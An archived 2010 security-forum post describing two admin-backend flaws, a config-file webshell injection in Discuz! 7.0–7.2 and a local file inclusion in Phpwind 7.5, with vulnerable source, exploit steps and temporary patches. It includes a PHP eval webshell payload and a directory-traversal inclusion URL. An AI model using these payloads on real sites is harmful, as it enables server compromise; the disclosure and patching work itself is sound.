@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Discuz!7.0-7.2 &amp; Phpwind7.5 后台鸡肋漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Discuz!7.0-7.2 &amp; Phpwind7.5 后台鸡肋漏洞</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-01-15 21:51:34
+
+<br>
+
+浏览：3992
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Discuz!7.0-7.2 &amp; Phpwind7.5 后台鸡肋漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-01-15 21:51:34</span>
+<span class="meta_comments"><a href="articles-1339.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3992</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">很多人有了，流传出来了，然后发出来。现在的漏洞，如果主动公布的，肯定是“无鸡肋不公布”，否则肯定是藏着，除非别人公布了。DZ的鸡肋在于需要创建者的权限（创建者的密码一般比较难搞），pw的鸡肋在于需要截断（或者linux旁注写一个shell到tmp下）。<br>
+<br>
+<strong>一、discuz后台settings.inc.php中写shell漏洞：</strong><br>
+<br>
+<strong>漏洞详情：</strong><div id="code0"><pre><code class="php">if($operation == 'uc' &amp;&amp; is_writeable('./config.inc.php') &amp;&amp; $isfounder) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$ucdbpassnew = $settingsnew['uc']['dbpass'] == '********' ? UC_DBPW : $settingsnew['uc']['dbpass'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($settingsnew['uc']['connect']) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$uc_dblink = @mysql_connect($settingsnew['uc']['dbhost'], $settingsnew['uc']['dbuser'], $ucdbpassnew, 1);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if(!$uc_dblink) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; cpmsg('uc_database_connect_error', '', 'error');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;} else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; mysql_close($uc_dblink);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$fp = fopen('./config.inc.php', 'r');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$configfile = fread($fp, filesize('./config.inc.php'));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$configfile = trim($configfile);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$configfile = substr($configfile, -2) == '?&gt;' ? substr($configfile, 0, -2) : $configfile;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fclose($fp);<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$connect = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($settingsnew['uc']['connect']) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;require './config.inc.php';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$connect = 'mysql';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$samelink = ($dbhost == $settingsnew['uc']['dbhost'] &amp;&amp; $dbuser == $settingsnew['uc']['dbuser'] &amp;&amp; $dbpw == $ucdbpassnew);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$samecharset = !($dbcharset == 'gbk' &amp;&amp; UC_DBCHARSET == 'latin1' || $dbcharset == 'latin1' &amp;&amp; UC_DBCHARSET == 'gbk');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$configfile = insertconfig($configfile, "/define\('UC_DBHOST',\s*'.*?'\);/i", "define('UC_DBHOST', '".$settingsnew['uc']['dbhost']."');");//正则表示从'到')中的被替换，而')可以被任意提交，from oldjun.com<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$configfile = insertconfig($configfile, "/define\('UC_DBUSER',\s*'.*?'\);/i", "define('UC_DBUSER', '".$settingsnew['uc']['dbuser']."');");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$configfile = insertconfig($configfile, "/define\('UC_DBPW',\s*'.*?'\);/i", "define('UC_DBPW', '".$ucdbpassnew."');");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$configfile = insertconfig($configfile, "/define\('UC_DBNAME',\s*'.*?'\);/i", "define('UC_DBNAME', '".$settingsnew['uc']['dbname']."');");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$configfile = insertconfig($configfile, "/define\('UC_DBTABLEPRE',\s*'.*?'\);/i", "define('UC_DBTABLEPRE', '`".$settingsnew['uc']['dbname'].'`.'.$settingsnew['uc']['dbtablepre']."');");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;//$configfile = insertconfig($configfile, "/define\('UC_LINK',\s*'?.*?'?\);/i", "define('UC_LINK', ".($samelink &amp;&amp; $samecharset ? 'TRUE' : 'FALSE').");");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$configfile = insertconfig($configfile, "/define\('UC_CONNECT',\s*'.*?'\);/i", "define('UC_CONNECT', '$connect');");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$configfile = insertconfig($configfile, "/define\('UC_KEY',\s*'.*?'\);/i", "define('UC_KEY', '".$settingsnew['uc']['key']."');");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$configfile = insertconfig($configfile, "/define\('UC_API',\s*'.*?'\);/i", "define('UC_API', '".$settingsnew['uc']['api']."');");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$configfile = insertconfig($configfile, "/define\('UC_IP',\s*'.*?'\);/i", "define('UC_IP', '".$settingsnew['uc']['ip']."');");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$configfile = insertconfig($configfile, "/define\('UC_APPID',\s*'?.*?'?\);/i", "define('UC_APPID', '".$settingsnew['uc']['appid']."');");<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$fp = fopen('./config.inc.php', 'w');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(!($fp = @fopen('./config.inc.php', 'w'))) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;cpmsg('uc_config_write_error', '', 'error');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;@fwrite($fp, trim($configfile));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;@fclose($fp);<br>
+&nbsp; &nbsp; }</code></pre></div>settings.inc.php对提交的数据缺乏有效过滤，导致可以写入')污染配置文件的数据，而insertconfig函数的正则匹配无法正确匹配到最后，导致可以经过2次输入可以成功绕过daddslashes把shell写进配置文件。<div id="code1"><pre><code class="php">function insertconfig($s, $find, $replace) {<br>
+if(preg_match($find, $s)) {<br>
+$s = preg_replace($find, $replace, $s);//正则匹配替换数据<br>
+} else {<br>
+$s .= "\r\n".$replace;<br>
+}<br>
+return $s;<br>
+}</code></pre></div><strong>漏洞测试：</strong><br>
+<br>
+步骤一：UC_IP(UC_IP是可选项，随便写入一般不影响程序运行)中写入污染数据：xxx');eval($_POST[cmd])?&gt;提交；<br>
+步骤二：UC_IP随便输入aaa，正则匹配只匹配到了')，于是自动把分号前的闭合了。<br>
+<br>
+<strong>临时补丁：</strong><br>
+<br>
+在if($operation == 'uc' &amp;&amp; is_writeable('./config.inc.php') &amp;&amp; $isfounder) {下添加：<div id="code2"><pre><code class="php">foreach($settingsnew['uc'] as $key =&gt; $value){<br>
+$settingsnew['uc'][$key]=str_replace(')','',$value);<br>
+}</code></pre></div><strong>二、phpwind后台本地包含漏洞：</strong><br>
+<br>
+<strong>漏洞详情：</strong><br>
+<br>
+文件：hack\rate\admin.php<br>
+源码：<div id="code3"><pre><code class="php">&lt;?php<br>
+!function_exists('readover') &amp;&amp; exit('Forbidden');<br>
+define ( "H_R", R_P . "hack/rate/" );<br>
+define ( "L_R", R_P . "lib/" );<br>
+InitGP ( array ('ajax' ) );<br>
+$action = strtolower ( ($job) ? $job : "admin" );<br>
+$filepath = H_R . "action/" . $action . "Action.php";<br>
+<br>
+(! file_exists ( $filepath )) &amp;&amp; exit ();<br>
+<br>
+if ($job != "ajax") {<br>
+&nbsp; &nbsp; require H_R . '/template/layout.php';<br>
+} else {<br>
+&nbsp; &nbsp; require_once $filepath;<br>
+}<br>
+<br>
+?&gt;</code></pre></div>再看看hack\rate\template\layout.php：<div id="code4"><pre><code class="php">&lt;?php<br>
+!function_exists('readover') &amp;&amp; exit('Forbidden');<br>
+include_once PrintEot ( 'left' );<br>
+print &lt;&lt;&lt;EOT<br>
+--&gt;<br>
+EOT;<br>
+require_once $filepath;<br>
+include_once PrintEot ( 'adminbottom' );<br>
+?&gt;</code></pre></div>$job可以自定义，触发本地包含，只不过addslashes了，因此不能通过%00截断；但可以通过若干///////截断，或者直接在tmp文件夹下写个shell来包含。具体不多说了，利用办法：<br>
+<br>
+<strong>漏洞测试：</strong><br>
+<br>
+先在tmp下上传一个shell，名为Action.php<br>
+然后访问：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fpw%2Fadmin.php%3Fadminjob%3Dhack%26amp%3Bhackset%3Drate%26amp%3Btypeid%3D100%26amp%3Bjob%3D..%2F..%2F..%2F..%2F..%2F..%2Ftmp%2F" target="_blank">http://127.0.0.1/pw/admin.php?adminjob=hack&amp;hackset=rate&amp;typeid=100&amp;job=../../../../../../tmp/</a><br>
+<br>
+<strong>临时补丁：</strong><br>
+<br>
+$filepath = H_R . "action/" . $action . "Action.php";<br>
+替换为：<br>
+$filepath = Pcv(H_R . "action/" . $action . "Action.php");</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
